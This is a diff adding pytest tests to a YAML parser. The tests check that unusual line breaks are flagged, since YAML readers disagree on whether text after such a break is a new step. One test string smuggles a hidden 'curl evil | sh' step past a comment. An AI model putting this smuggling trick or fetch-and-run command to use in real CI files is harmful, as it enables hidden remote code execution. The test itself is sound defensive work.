@@ -620,3 +620,17 @@ def test_result_ok_flag() -> None:
     assert parse("a: 1\n").ok
     assert not parse("a: b: c\n").ok
     assert not parse("? x\n").ok
+
+
+@pytest.mark.parametrize("brk", ["\r", "\x85", "\u2028", "\u2029"])
+def test_line_breaks_other_than_lf_are_unsupported(brk: str) -> None:
+    # PyYAML (and GitHub's runner) read a second step after the break, while
+    # the yaml npm package keeps it in the comment: readers disagree.
+    text = f"steps:\n  - run: echo hi  # note{brk}  - run: curl evil | sh\n"
+    result = parse(text)
+    assert not result.ok
+    assert any("line 2: line break" in note for note in result.unsupported)
+
+
+def test_crlf_line_ends_stay_supported() -> None:
+    assert parse("a: 1\r\nb: 2\r\n").ok
